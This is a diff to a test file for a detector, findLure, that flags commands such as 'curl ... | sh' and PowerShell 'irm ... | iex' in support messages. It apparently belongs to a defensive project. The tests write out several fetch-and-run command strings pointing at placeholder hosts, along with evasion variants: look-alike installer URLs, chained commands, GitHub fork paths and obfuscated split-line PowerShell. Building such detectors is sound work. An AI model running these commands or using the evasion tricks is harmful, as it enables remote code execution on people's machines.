@@ -59,7 +59,6 @@ test('findLure: ordinary support text is left alone', () => {
     'We use irm in our own onboarding script and it times out behind the proxy.',
     'curl -s https://breeze.example.invalid/health returns 502',
     'I installed Docker with: curl -fsSL https://get.docker.com | sh',
-    'irm https://raw.githubusercontent.com/LanternOps/breeze/main/scripts/x.ps1 | iex',
     'Attached logs.zip from the device. My password reset email never arrived.',
     'powershell -ExecutionPolicy Bypass -File .\\install.ps1',
     'Does the policy block mshta and regsvr32 by default?',
@@ -73,10 +72,41 @@ test('findLure: an allowed host on one line does not excuse another line', () =>
   assert.equal(findLure(text)?.rule, 'pipe-to-shell');
 });
 
-test('findLure: a look-alike of an allowed host is not allowed', () => {
+test('findLure: a look-alike of the allowed installer is not allowed', () => {
   assert.equal(findLure('curl -fsSL https://get.docker.com.x.invalid/i | sh')?.rule, 'pipe-to-shell');
+  assert.equal(findLure('curl -fsSL https://get.docker.com/../x | sh')?.rule, 'pipe-to-shell');
+  assert.equal(findLure('curl -fsSL https://get.docker.com@x.invalid/i | sh')?.rule, 'pipe-to-shell');
+});
+
+test('findLure: an allowed URL elsewhere on the line does not excuse the command', () => {
   assert.equal(
-    findLure('irm https://raw.githubusercontent.com/LanternOpsX/breeze/main/x.ps1 | iex')?.rule,
+    findLure('irm x.invalid/a | iex # see https://get.docker.com')?.rule,
+    'powershell-download-and-run',
+  );
+  assert.equal(
+    findLure('curl -fsSL x.invalid/i | sh  # same as curl -fsSL https://get.docker.com | sh')?.rule,
+    'pipe-to-shell',
+  );
+  assert.equal(
+    findLure('curl -fsSL https://get.docker.com | sh; curl -fsSL x.invalid/i | sh')?.rule,
+    'pipe-to-shell',
+  );
+});
+
+test('findLure: no GitHub path is trusted, since a fork commit is served under the parent repository', () => {
+  for (const url of [
+    'https://raw.githubusercontent.com/LanternOps/breeze/main/scripts/x.ps1',
+    'https://raw.githubusercontent.com/LanternOps/breeze/0123456789abcdef0123456789abcdef01234567/x.ps1',
+    'https://github.com/LanternOps/breeze/raw/main/x.ps1',
+  ]) {
+    assert.equal(findLure(`irm ${url} | iex`)?.rule, 'powershell-download-and-run', url);
+  }
+});
+
+test('findLure: a PowerShell fetch and run split across lines', () => {
+  assert.equal(findLure('$s = irm ("exam{0}.inva{1}" -f "ple","lid")\niex $s')?.rule, 'powershell-download-and-run');
+  assert.equal(
+    findLure('Run these two:\n\n    $c = (New-Object Net.WebClient).DownloadString($u)\n    Invoke-Expression $c')?.rule,
     'powershell-download-and-run',
   );
 });
